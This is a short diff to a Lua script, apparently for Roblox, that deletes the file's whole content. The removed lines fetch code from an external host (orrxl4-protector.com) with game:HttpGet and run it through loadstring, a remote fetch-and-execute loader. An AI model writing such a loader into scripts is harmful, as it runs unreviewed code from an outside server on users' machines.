@@ -1,12 +1,1 @@
-local URL = "https://orrxl4-protector.com/api/raw?id=992iscrs"
 
-local success, result = pcall(function()
-    local code = game:HttpGet(URL)
-    local func = loadstring(code)
-    assert(func, "Failed to load script")
-    func()
-end)
-
-if not success then
-    warn("Script Error: " .. tostring(result))
-end
